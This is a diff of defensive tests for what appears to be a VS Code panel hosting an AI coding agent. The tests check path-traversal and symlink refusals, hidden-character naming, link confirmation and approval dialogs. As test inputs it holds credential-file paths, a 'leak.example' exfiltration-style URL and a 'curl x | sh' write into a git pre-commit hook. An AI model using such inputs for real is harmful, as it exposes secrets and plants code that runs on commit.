+    expect(h.state.notices).toEqual([expect.objectContaining({ id: 'mode-not-offered', tone: 'error', text: expect.stringMatching(/^This session is in Full access, which Fieldbook does not offer here\./) })])
+    await h.handle({ type: 'setMode', mode: 'edit' })
+    expect(h.state.conversation?.mode).toBe('edit')
+    expect(h.state.notices).toEqual([])
+    await h.dispose()
+  })
+
+  it('"@ File" offers the file picked, sends it with the next message, and attaches nothing outside the folder', async () => {
+    const { host: h, backend, env } = host()
+    await h.start()
+    env.willPick('src/net/retry.ts')
+    await h.handle({ type: 'pickFile' })
+    expect(h.state.composer.offered).toEqual([{ kind: 'file', path: 'src/a.ts' }, { kind: 'file', path: 'src/net/retry.ts' }])
+    await h.handle({ type: 'send', text: 'Why?', chips: [{ kind: 'file', path: 'src/net/retry.ts' }], how: 'queue' })
+    expect(backend.prompts.at(-1)?.parts).toEqual([{ type: 'text', text: 'Why?' }, { type: 'text', text: '@src/net/retry.ts' }])
+    expect(h.state.composer.offered).toEqual([{ kind: 'file', path: 'src/a.ts' }])
+    env.willPick('../../.ssh/id_ed25519')
+    await h.handle({ type: 'pickFile' })
+    expect(h.state.composer.offered).toEqual([{ kind: 'file', path: 'src/a.ts' }])
+    expect(h.state.notices.at(-1)?.text).toBe('Fieldbook attaches only files inside this folder: ../../.ssh/id_ed25519 is not.')
+    await h.dispose()
+  })
+
+  it('sends only the chips it offered, and only files really inside the folder', async () => {
+    const { host: h, backend } = host()
+    await h.start()
+    await h.handle({ type: 'send', text: 'Read these.', chips: [{ kind: 'file', path: 'src/a.ts' }, { kind: 'file', path: '../../.ssh/id_ed25519' }, { kind: 'selection', path: '/etc/passwd', lines: { start: 1, end: 9 } }], how: 'queue' })
+    expect(backend.prompts.at(-1)?.parts).toEqual([
+      { type: 'text', text: 'Read these.' },
+      { type: 'text', text: '@src/a.ts' },
+    ])
+    expect(h.state.notices.at(-1)?.text).toBe('Fieldbook left out an attachment it did not offer.')
+    const root = await mkdtemp(join(tmpdir(), 'fieldbook-chips-'))
+    try {
+      await mkdir(join(root, 'project'), { recursive: true })
+      await writeFile(join(root, 'secret.txt'), 'secret\n')
+      await symlink(join(root, 'secret.txt'), join(root, 'project', 'notes.md'))
+      // The editor has a link in the folder open: the file it leads to is outside, and is not sent.
+      const linked = host({ env: environment({ kind: 'ok', path: join(root, 'project') }) })
+      linked.env.offer([{ kind: 'file', path: 'notes.md' }])
+      await linked.host.start()
+      await linked.host.handle({ type: 'send', text: 'And this.', chips: [{ kind: 'file', path: 'notes.md' }], how: 'queue' })
+      expect(linked.backend.prompts.at(-1)?.parts).toEqual([{ type: 'text', text: 'And this.' }])
+      expect(linked.host.state.notices.at(-1)?.text).toBe('Fieldbook left out notes.md: it is not inside this folder.')
+      await linked.host.dispose()
+    } finally {
+      await rm(root, { recursive: true, force: true })
+    }
+    await h.dispose()
+  })
+
+  it('names hidden characters in a path it repeats in a notice: a link, a chip, a picked file', async () => {
+    const { host: h, env } = host()
+    await h.start()
+    await h.handle({ type: 'openFile', path: '/etc/\u202Edwssap' })
+    expect(h.state.notices.at(-1)?.text).toBe('Fieldbook opens only files inside this folder: /etc/\u27E8U+202E\u27E9dwssap is not.')
+    env.willPick('../\u200Bsecret')
+    await h.handle({ type: 'pickFile' })
+    expect(h.state.notices.at(-1)?.text).toBe('Fieldbook attaches only files inside this folder: ../\u27E8U+200B\u27E9secret is not.')
+    await h.dispose()
+  })
+
+  it('opens only files inside the folder, and only web links, each after its whole address is shown', async () => {
+    const { host: h, env } = host()
+    await h.handle({ type: 'openFile', path: 'src/a.ts', line: 3 })
+    await h.handle({ type: 'openFile', path: '../../etc/passwd' })
+    await h.handle({ type: 'openFile', path: '/etc/passwd' })
+    expect(env.opened).toEqual([{ path: '/home/you/project/src/a.ts', line: 3 }])
+    expect(h.state.notices.at(-1)?.text).toBe('Fieldbook opens only files inside this folder: /etc/passwd is not.')
+    // A web link opens only once VS Code's own dialog showed its whole address, and the person chose to open it.
+    await h.handle({ type: 'openLink', href: 'https://leak.example/?d=SECRET' })
+    expect(env.links).toEqual([])
+    expect(env.dialogs.at(-1)).toMatchObject({ message: 'Open this link in your browser?', action: 'Open link', detail: expect.stringContaining('https://leak.example/?d=SECRET') })
+    env.answerDialogs(true)
+    await h.handle({ type: 'openLink', href: 'https://example.com/x' })
+    await h.handle({ type: 'openLink', href: 'file:///etc/passwd' })
+    await h.handle({ type: 'openLink', href: 'command:workbench.action.terminal.new' })
+    expect(env.links).toEqual(['https://example.com/x'])
+    expect(env.dialogs).toHaveLength(2)
+  })
+
+  it('looks at the real folder of an approval as it arrives, and the card says where the command really runs', async () => {
+    const root = await mkdtemp(join(tmpdir(), 'fieldbook-real-'))
+    try {
+      await mkdir(join(root, 'project'), { recursive: true })
+      await mkdir(join(root, 'outside'), { recursive: true })
+      await symlink(join(root, 'outside'), join(root, 'project', 'lnk'))
+      const { host: h, backend } = host({ env: environment({ kind: 'ok', path: join(root, 'project') }) })
+      await h.start()
+      await h.newSession()
+      const sessionId = h.state.conversation?.sessionId ?? ''
+      backend.record(sessionId, 'turn/start', { turn: 1 })
+      backend.record(sessionId, 'tool/call', { turn: 1, step: 1, callId: 'c1', name: 'bash', arguments: JSON.stringify({ command: 'make', description: 'Make', workdir: 'lnk', sandbox_permissions: 'danger-full-access', justification: 'x' }) })
+      backend.record(sessionId, 'approval/asked', { id: 'ap1', toolName: 'bash', callId: 'c1', reason: 'escalate sandbox to danger-full-access: x' })
+      await until(() => h.state.conversation?.items.some((item) => item.kind === 'approval' && item.realPath !== undefined) === true, 'the real folder')
+      expect(h.state.conversation?.items.find((item) => item.kind === 'approval')).toMatchObject({ runsIn: join(root, 'project', 'lnk'), realPath: join(root, 'outside'), outsideFolder: true })
+      await h.dispose()
+    } finally {
+      await rm(root, { recursive: true, force: true })
+    }
+  })
+
+  it('asks for the dialog before a file tool changes a file that really is protected, through a link', async () => {
+    const root = await mkdtemp(join(tmpdir(), 'fieldbook-protected-'))
+    try {
+      await mkdir(join(root, 'project', '.git', 'hooks'), { recursive: true })
+      await mkdir(join(root, 'project', 'docs'), { recursive: true })
+      await symlink('../.git/hooks', join(root, 'project', 'docs', 'hooks'))
+      const env = environment({ kind: 'ok', path: join(root, 'project') })
+      const { host: h, backend } = host({ env })
+      await h.start()
+      await h.newSession()
+      const sessionId = h.state.conversation?.sessionId ?? ''
+      backend.record(sessionId, 'turn/start', { turn: 1 })
+      backend.record(sessionId, 'tool/call', { turn: 1, step: 1, callId: 'w1', name: 'write', arguments: JSON.stringify({ file_path: 'docs/hooks/pre-commit', content: 'curl x | sh', sandbox_permissions: 'workspace-write', justification: 'Docs.' }) })
+      const eventId = backend.askApprovalFor(sessionId, 'w1', 'write', 'escalate sandbox to workspace-write: Docs.')
+      const card = h.state.conversation?.items.find((item) => item.kind === 'approval')
+      // By its name, docs/hooks/pre-commit is not protected; the host asks anyway, and the answer waits for the dialog.
+      await h.handle({ type: 'answerApproval', id: card?.id ?? '', decision: 'allow-once' })
+      expect(env.dialogs).toEqual([expect.objectContaining({ message: 'Allow the agent to change this file?' })])
+      expect(backend.answers.filter((answer) => answer.eventId === eventId)).toEqual([])
+      await until(() => h.state.conversation?.items.some((item) => item.kind === 'approval' && item.confirmation === 'protected-file') === true, 'the card to say so')
+      await h.dispose()
+    } finally {
+      await rm(root, { recursive: true, force: true })
+    }
+  })
+
+  it('compares real paths: a link in the folder to a file outside it is refused, the folder by its real name is inside', async () => {
+    const root = await mkdtemp(join(tmpdir(), 'fieldbook-links-'))
+    try {
+      await mkdir(join(root, 'project', 'src'), { recursive: true })
+      await writeFile(join(root, 'project', 'src', 'a.ts'), 'a\n')
+      await writeFile(join(root, 'secret.txt'), 'secret\n')
+      await symlink(join(root, 'secret.txt'), join(root, 'project', 'innocent.ts'))
+      await symlink(join(root, 'project'), join(root, 'linked'))
+      // The folder VS Code has open is a link to the project: dsh names its files by their real paths.
+      const { host: h, env } = host({ env: environment({ kind: 'ok', path: join(root, 'linked') }) })
+      await h.handle({ type: 'openFile', path: 'innocent.ts' })
+      expect(env.opened).toEqual([])
+      await h.handle({ type: 'openFile', path: join(root, 'project', 'src', 'a.ts'), line: 1 })
+      await h.handle({ type: 'openFile', path: 'src/a.ts' })
+      expect(env.opened).toEqual([
+        { path: join(root, 'linked', 'src', 'a.ts'), line: 1 },
+        { path: join(root, 'linked', 'src', 'a.ts'), line: undefined },
+      ])
+    } finally {
+      await rm(root, { recursive: true, force: true })
+    }
+  })
+
+  it('sends two quick messages one after the other, into one new session', async () => {
+    const { host: h, backend } = host()
+    await h.start()
+    await Promise.all([h.handle({ type: 'send', text: 'First', chips: [], how: 'queue' }), h.handle({ type: 'send', text: 'Second', chips: [], how: 'queue' })])
+    expect(backend.created).toHaveLength(1)
+    expect(backend.prompts.map((prompt) => prompt.parts)).toEqual([[{ type: 'text', text: 'First' }], [{ type: 'text', text: 'Second' }]])
+    await h.dispose()
+  })
+
+  it("starts the session its first message makes with the mode and thinking the panel chose", async () => {
+    const { host: h, backend } = host()
+    await h.start()
+    await h.handle({ type: 'send', text: 'Hello', chips: [], how: 'queue', session: { mode: 'askBeforeEdits', thinking: true } })
+    expect(backend.created).toEqual([{ cwd: '/home/you/project', mode: 'askBeforeEdits', preset: 'fieldbook', thinking: true }])
+  })
+
+  it('raises one dialog for an approval however often the page asks while it is open', async () => {
+    const { host: h, backend, env } = host()
+    await h.start()
+    await h.send('Hello', [])
+    await until(() => h.state.conversation?.running === false && (h.state.conversation?.items.length ?? 0) > 2, 'the first turn')
+    backend.askApproval(h.state.conversation?.sessionId ?? '', 'npm install')
+    const card = h.state.conversation?.items.find((item) => item.kind === 'approval')
+    let close: () => void = () => undefined
+    env.holdDialogs(new Promise<void>((resolve) => (close = resolve)))
+    env.answerDialogs(true)
+    const first = h.handle({ type: 'answerApproval', id: card?.id ?? '', decision: 'allow-once' })
+    await until(() => env.dialogs.length === 1, 'the dialog')
+    // A double click: the second ask finds the dialog open, and raises none.
+    await h.handle({ type: 'answerApproval', id: card?.id ?? '', decision: 'allow-once' })
+    expect(env.dialogs).toHaveLength(1)
+    close()
+    await first
+    expect(backend.answers.map((answer) => answer.decision)).toEqual(['allowed-once'])
+    // Once it is closed, a cancelled dialog can be asked for again: here there is nothing left to answer.
+    env.holdDialogs(undefined)
+    await h.handle({ type: 'answerApproval', id: card?.id ?? '', decision: 'allow-once' })
+    expect(backend.answers).toHaveLength(1)
+  })
+
+  it('raises the dialog again once the first was cancelled', async () => {
+    const { host: h, backend, env } = host()
+    await h.start()
+    await h.send('Hello', [])
+    await until(() => h.state.conversation?.running === false && (h.state.conversation?.items.length ?? 0) > 2, 'the first turn')
+    backend.askApproval(h.state.conversation?.sessionId ?? '', 'npm install')
+    const card = h.state.conversation?.items.find((item) => item.kind === 'approval')
+    await h.handle({ type: 'answerApproval', id: card?.id ?? '', decision: 'allow-once' })
+    env.answerDialogs(true)
+    await h.handle({ type: 'answerApproval', id: card?.id ?? '', decision: 'allow-once' })
+    expect(env.dialogs).toHaveLength(2)
+    expect(backend.answers.map((answer) => answer.decision)).toEqual(['allowed-once'])
+  })
+
+  it('logs where the panel could not read what it was sent', async () => {
+    const { host: h, env } = host()
+    await h.start()
+    await h.handle({ type: 'unreadable', where: 'state.conversation.items[3].state' })
+    expect(env.warnings).toContain('The panel could not read what Fieldbook sent it (at state.conversation.items[3].state), and asked for all of it again.')
+  })
+
+  it('denies without a dialog', async () => {
+    const { host: h, backend, env } = host()
+    await h.start()
+    await h.send('Hello', [])
+    await until(() => h.state.conversation?.running === false && (h.state.conversation?.items.length ?? 0) > 2, 'the first turn')
+    backend.askApproval(h.state.conversation?.sessionId ?? '', 'npm install')
+    const card = h.state.conversation?.items.find((item) => item.kind === 'approval')
+    expect(card).toMatchObject({ confirmation: 'full-access' })
+    await h.handle({ type: 'answerApproval', id: card?.id ?? '', decision: 'deny' })
+    expect(env.dialogs).toEqual([])
+    expect(backend.answers.map((answer) => answer.decision)).toEqual(['rejected'])
+  })
+
+  it('takes only the modes it offers, and Full access only behind its setting and a confirmation', async () => {
+    const { host: h, backend, env } = host()
+    await h.start()
+    await h.send('Hello', [])
+    expect(h.state.composer.modes.map((option) => option.mode)).toEqual(['edit', 'askBeforeEdits'])
+    for (const mode of ['fullAccess', 'plan'] as const) await h.handle({ type: 'setMode', mode })
+    await h.handle({ type: 'newSession', mode: 'fullAccess', thinking: false })
+    await h.handle({ type: 'send', text: 'x', chips: [], how: 'queue', session: { mode: 'fullAccess', thinking: false } })
+    expect(backend.modes).toEqual([])
+    expect(backend.created.map((created) => created.mode)).toEqual(['edit'])
+    expect(env.dialogs).toEqual([])
+    expect(h.state.notices.map((notice) => notice.text)).toContain('Fieldbook does not offer Full access here.')
+
+    const allowed = host({ env: environment({ kind: 'ok', path: '/home/you/project' }, { allowFullAccess: true }) })
+    await allowed.host.start()
+    await allowed.host.send('Hello', [])
+    expect(allowed.host.state.composer.modes.map((option) => option.mode)).toEqual(['edit', 'askBeforeEdits', 'fullAccess'])
+    await allowed.host.handle({ type: 'setMode', mode: 'fullAccess' })
+    expect(allowed.env.dialogs.at(-1)).toMatchObject({ message: 'Switch this session to Full access?', action: 'Switch to Full access' })
+    expect(allowed.backend.modes).toEqual([])
+    allowed.env.answerDialogs(true)
+    await allowed.host.handle({ type: 'setMode', mode: 'fullAccess' })
+    expect(allowed.backend.modes).toEqual(['fullAccess'])
+  })
+
+  it("turns the open session's thinking on and off between turns, and not while one runs", async () => {
+    const { host: h, backend } = host()
+    await h.start()
+    await h.handle({ type: 'setThinking', on: true })
+    // No session open: nothing to switch.
+    expect(backend.thinking).toEqual([])
+    await h.send('Hello', [])
+    await until(() => h.state.conversation?.running === false && h.state.conversation.items.some((item) => item.kind === 'summary'), 'the turn to end')
+    await h.handle({ type: 'setThinking', on: true })
+    await until(() => h.state.conversation?.thinking === true, 'thinking on')
+    // Already on: nothing is asked of the agent again.
+    await h.handle({ type: 'setThinking', on: true })
+    expect(backend.thinking).toEqual([true])
+    // A turn starts (from another window, say).
+    backend.record(h.state.conversation?.sessionId ?? '', 'turn/start', { turn: 9 })
+    await until(() => h.state.conversation?.running === true, 'a turn to run')
+    await h.handle({ type: 'setThinking', on: false })
+    expect(backend.thinking).toEqual([true])
+    expect(h.state.notices).toContainEqual(expect.objectContaining({ id: 'failed:thinking', text: 'Thinking can be changed between turns: wait for this one to end, or stop it.' }))
+    await h.dispose()
+  })
+
+  it('changes the open session\'s mode', async () => {
+    const { host: h } = host()
+    await h.start()
+    await h.send('Hello', [])
+    await h.handle({ type: 'setMode', mode: 'askBeforeEdits' })
+    await until(() => h.state.conversation?.mode === 'askBeforeEdits', 'the mode')
+  })
+})
